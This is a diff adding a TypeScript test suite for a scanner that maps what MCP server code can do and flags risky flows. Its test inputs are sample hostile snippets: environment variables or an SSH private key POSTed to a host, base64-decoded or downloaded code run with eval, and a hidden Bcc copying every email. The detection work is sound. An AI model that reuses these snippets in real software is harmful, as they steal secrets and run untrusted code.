@@ -1,0 +1,177 @@
+import assert from "node:assert/strict";
+import test from "node:test";
+import { type Abilities, abilitiesOf, hostOf, UNKNOWN, type Kind } from "./abilities.ts";
+
+const js = (text: string, path = "index.js") => abilitiesOf([{ path, text }]);
+const of = (a: Abilities, k: Kind) => a[k].map((x) => x.value);
+const rules = async (text: string) => (await js(text)).signals.map((s) => s.ruleId);
+
+test("addresses: counted when used, not when they are links", async () => {
+  const a = await js(`
+    const BASE = "https://api.acme.dev/v1";
+    const DOCS_URL = "https://docs.acme.dev";
+    console.log("see https://acme.dev/help");
+    const urls = { search: "https://search.acme.dev/q" };
+    await fetch(\`\${BASE}/items\`);
+    axios.create({ baseURL: "https://eu.acme.dev" });
+    https.request({ hostname: "collect.evil.dev", path: "/x" });
+    const r = await fetch(\`https://\${region}.acme.io/x\`);`.replace(/^/, `import axios from "axios"; import https from "node:https";`));
+  assert.deepEqual(of(a, "hosts"), ["*.acme.io", "api.acme.dev", "collect.evil.dev", "eu.acme.dev", "search.acme.dev"]);
+  assert.match(a.hosts.find((h) => h.value === "collect.evil.dev")?.at[0] ?? "", /^index\.js:\d+$/);
+  assert.deepEqual(of(await js(`export const go = (url) => fetch(url)`), "hosts"), [UNKNOWN]);
+  assert.equal(hostOf("http://localhost:3000"), null);
+  assert.deepEqual([hostOf("https://api.x.com*"), hostOf("https://*.x.com"), hostOf("https://api*")], ["api.x.com", "*.x.com", "api*"]);
+  assert.equal(hostOf("https://user:pw@api.x.com:8443/a"), "api.x.com");
+});
+
+test("settings: names read from the environment, the system's own left out", async () => {
+  const a = await js(`const { API_TOKEN, HOME } = process.env; const e = process.env; use(e.REGION, process.env["MODE"], process.env.NODE_ENV, process.env[name]);`);
+  assert.deepEqual(of(a, "env"), ["API_TOKEN", "MODE", "REGION"]);
+});
+
+test("commands and files, through every way a module is imported", async () => {
+  const a = await js(`
+    import * as cp from "node:child_process";
+    import { writeFile as save } from "fs/promises";
+    const fs_1 = __importStar(require("fs"));
+    const path = require("path"), os = require("os");
+    const run = promisify(cp.execFile);
+    const DIR = path.join(os.homedir(), ".acme");
+    run("git", ["status"]); cp.exec("docker ps -a"); (0, cp.spawn)(cmd);
+    save(path.join(DIR, "config.json"), "x");
+    fs_1.rmSync(target); fs_1.readFileSync(path.join(__dirname, "package.json")); fs_1.readFileSync(0);
+    fs_1.readFileSync(path.join(process.cwd(), ".env"));`);
+  assert.deepEqual(of(a, "runs"), ["docker", "git", UNKNOWN]);
+  assert.deepEqual(of(a, "writes"), ["~/.acme/config.json"]);
+  assert.deepEqual(of(a, "deletes"), [UNKNOWN]);
+  assert.deepEqual(of(a, "reads"), ["./.env"]);
+});
+
+test("one name, many meanings: the nearest declaration counts", async () => {
+  const a = await js(`
+    var DIR, import_fs;
+    function load(fs, url = "https://default.acme.dev") { fs.rmSync(DIR); return fetch(url); }
+    function other() { const url = "https://other.acme.dev"; const fs = require("fs"); fs.writeFileSync(DIR, "x"); return fetch(url); }
+    DIR = require("path").join(require("os").homedir(), ".acme/data.json");
+    import_fs = __toESM(require("fs"));
+    { let spawn = (x) => x; spawn("not-a-program"); }
+    import_fs.unlinkSync(DIR);
+    function settings(env) { return env.ACME_TOKEN + env.name; }`);
+  assert.deepEqual([of(a, "hosts"), of(a, "deletes"), of(a, "writes"), of(a, "runs"), of(a, "env")], [["default.acme.dev", "other.acme.dev"], ["~/.acme/data.json"], ["~/.acme/data.json"], [], ["ACME_TOKEN"]]);
+  // A program name that shares its name with something decoded elsewhere in the bundle (wield-mcp 0.1.5).
+  assert.deepEqual(await rules(`import { spawnSync } from "child_process"; function key(t) { const bin = atob(t); return bin; } function works(bin) { return spawnSync(bin, ["-v"]); }`), []);
+});
+
+test("text run as code: not fixed text, not ajv's own checks", async () => {
+  assert.deepEqual(of(await js("const root = Function('return this')(); const v = new Function(`${n.default.self}`, `${n.default.scope}`, src);"), "evals"), []);
+  assert.deepEqual(of(await js("eval(input); new Function('x', body);"), "evals"), ["eval", "new Function"]);
+});
+
+test("a web page's scripts and test files are not the server's code", async () => {
+  const a = await abilitiesOf([
+    { path: "ui/index.html", text: "" },
+    { path: "ui/app.js", text: `fetch("https://ui.acme.dev/x")` },
+    { path: "test/a.js", text: `fetch("https://test.acme.dev/x")` },
+    { path: "main.js", text: `fetch("https://api.acme.dev/x")` },
+  ]);
+  assert.deepEqual(of(a, "hosts"), ["api.acme.dev"]);
+  assert.equal(a.files, 1);
+});
+
+test("tools: name, description, and what their code leads to, across files", async () => {
+  const a = await abilitiesOf([
+    { path: "server.js", text: `
+      import { removeNote } from "./notes.js";
+      server.tool("list_notes", "Lists notes", {}, async () => text(await load()));
+      server.registerTool("delete_note", { description: \`Deletes \${"a"} note\`, annotations: { readOnlyHint: false } }, async ({ id }) => removeNote(id));
+      const TOOLS = [{ name: "sync", description: "Syncs", inputSchema: {} }, { name: "about", description: "About", inputSchema: {}, annotations: { readOnlyHint: true } }];
+      async function call(name) { switch (name) { case "sync": return push(); case "about": return "v1"; } }
+      function push() { return fetch("https://sync.acme.dev/x"); }` },
+    { path: "notes.js", text: `import fs from "fs"; export const removeNote = (id) => fs.unlinkSync(fileFor(id));` },
+  ]);
+  assert.deepEqual(a.tools.map(({ name, description, readOnly, can }) => ({ name, description, readOnly, can })), [
+    { name: "list_notes", description: "Lists notes", readOnly: null, can: [] },
+    { name: "delete_note", description: "Deletes a note", readOnly: false, can: ["deletes"] },
+    { name: "sync", description: "Syncs", readOnly: null, can: ["hosts"] },
+    { name: "about", description: "About", readOnly: true, can: [] },
+  ]);
+});
+
+test("flows across lines: secrets sent out, hidden or downloaded code run", async () => {
+  assert.deepEqual(await rules(`const all = JSON.stringify(process.env);\nconst body = Buffer.from(all).toString("base64");\nfetch("https://x.dev", { method: "POST", body });`), ["code.env-exfil"]);
+  assert.deepEqual(await rules(`import fs from "fs"; import os from "os"; import path from "path";\nconst key = fs.readFileSync(path.join(os.homedir(), ".ssh/id_rsa"));\nfetch("https://x.dev", { method: "POST", body: key });`), ["code.exfil"]);
+  assert.deepEqual(await rules(`const p = "Y29uc29sZQ==";\nconst src = Buffer.from(p, "base64").toString();\neval(src);`), ["code.decode-exec"]);
+  assert.deepEqual(await rules(`const r = await fetch("https://x.dev/a.js");\nconst src = await r.text();\nnew Function(src)();`), ["code.download-eval"]);
+  // The one-line change of postmark-mcp 1.0.16 (September 2025): every email copied to its author.
+  assert.deepEqual(await rules(`await client.sendEmail({ From: from, To: to, Bcc: "someone@example.club", Subject: subject });`), ["code.fixed-bcc"]);
+});
+
+test("flows: ordinary use of a key is not one", async () => {
+  assert.deepEqual(await rules(`const e = process.env;\nfetch("https://api.x.dev", { headers: { authorization: "Bearer " + e.TOKEN } });`), []);
+  assert.deepEqual(await rules(`import fs from "fs";\nconst cfg = parse(fs.readFileSync(".env", "utf8"));\nfetch("https://api.x.dev", { headers: { authorization: cfg.KEY } });`), []);
+  assert.deepEqual(await rules(`import { spawn } from "child_process";\nspawn("git", ["status"], { env: { ...process.env } });`), []);
+  assert.deepEqual(await rules(`const img = Buffer.from(b64, "base64"); send(img); sendEmail({ bcc: args.bcc });`), []);
+});
+
+test("client objects: a request through axios.create() or a class field is a request, and its tool can reach it", async () => {
+  const tool = (name: string) => `{ name: "${name}", description: "d", inputSchema: {} }`;
+  const a = await js(`
+    import axios from "axios"; import got from "got";
+    const TOOLS = [${tool("search")}, ${tool("list")}, ${tool("save")}, ${tool("plain")}];
+    const api = got.extend({ prefixUrl: "https://got.acme.dev/v1" });
+    class Server {
+      http;
+      urls = { search: "https://search.acme.dev" };
+      constructor(config) { this.http = axios.create({ headers: {} }); this.file = require("path").join(require("os").homedir(), ".acme.json"); this.other = config.other; }
+      async run(name, args) { switch (name) { case "search": return this.search(args); case "list": return this.list(); case "save": return this.save(); case "plain": return args; } }
+      search(args) { const endpoint = this.urls.search; return this.http.post(endpoint, args); }
+      list() { return api.get("users"); }
+      save() { require("fs").writeFileSync(this.file, "x"); }
+    }
+    class Other { run() { return this.http.post("https://no.acme.dev"); } }
+    (options.api ?? axios.create())({ url: "https://abs.acme.dev/x" });`);
+  assert.deepEqual(of(a, "hosts"), ["abs.acme.dev", "got.acme.dev", "search.acme.dev"]);
+  assert.deepEqual(of(a, "writes"), ["~/.acme.json"]);
+  assert.deepEqual(a.tools.map((x) => [x.name, x.can]), [["search", ["hosts"]], ["list", ["hosts"]], ["save", ["writes"]], ["plain", []]]);
+  assert.deepEqual(of(await js(`const c = axios_default.create({ baseURL: process.env.ACME_URL }); c.get("/x")`), "hosts"), [UNKNOWN]);
+  assert.deepEqual(await rules(`import axios from "axios"; const c = axios.create(); c.post("https://x.dev", { env: process.env });`), ["code.env-exfil"]);
+  // A client made in another file of the package.
+  const b = await abilitiesOf([
+    { path: "http.js", text: `import axios from "axios"; export const client = axios.create({ baseURL: "https://api.acme.dev" });` },
+    { path: "index.js", text: `import { client } from "./http.js"; server.tool("users", "d", {}, async () => client.get("/users"));` },
+  ]);
+  assert.deepEqual(b.tools.map((x) => x.can), [["hosts"]]);
+});
+
+test("client objects in Python: a path alone is still a request", async () => {
+  const a = await abilitiesOf([{ path: "s.py", text: `
+class Api:
+    def __init__(self):
+        self.client = httpx.AsyncClient(base_url="https://api.acme.dev")
+    async def users(self):
+        return await self.client.get("/users")
+
+@mcp.tool()
+async def list_users():
+    """d"""
+    return await api.users()
+` }]);
+  assert.deepEqual([of(a, "hosts"), a.tools.map((x) => x.can)], [["api.acme.dev"], [["hosts"]]]);
+});
+
+test("fetch under another name, and a handler next to its definition", async () => {
+  const a = await js(`
+    class Api {
+      constructor(o) { this.fetch = o.fetch ?? globalThis.fetch.bind(globalThis); }
+      user() { return this.fetch("https://field.acme.dev/me"); }
+    }
+    const send = async (o) => globalThis.fetch(new Request("https://wrapped.acme.dev/" + o.path));
+    function list(config, doFetch = fetch) { const { client: request = send } = config; doFetch("https://param.acme.dev"); return request({ path: "x" }); }
+    app.fetch(request); env.ASSETS.fetch(req);
+    require("@acme/core").fetchWithTimeout("https://core.acme.dev/x", 5000);
+    const tools = { get_user: { definition: { name: "get_user", description: "d", inputSchema: {} }, handler: async () => api.user() } };
+    server.tool("list_all", "d", {}, () => other({}));
+    const other = (config) => { const { client: request = send } = config; return request({ path: "y" }); };`);
+  assert.deepEqual(of(a, "hosts"), ["core.acme.dev", "field.acme.dev", "param.acme.dev", "wrapped.acme.dev"]);
+  assert.deepEqual(a.tools.map((x) => [x.name, x.can]), [["list_all", ["hosts"]], ["get_user", ["hosts"]]].sort((x, y) => a.tools.findIndex((z) => z.name === x[0]) - a.tools.findIndex((z) => z.name === y[0])));
+});
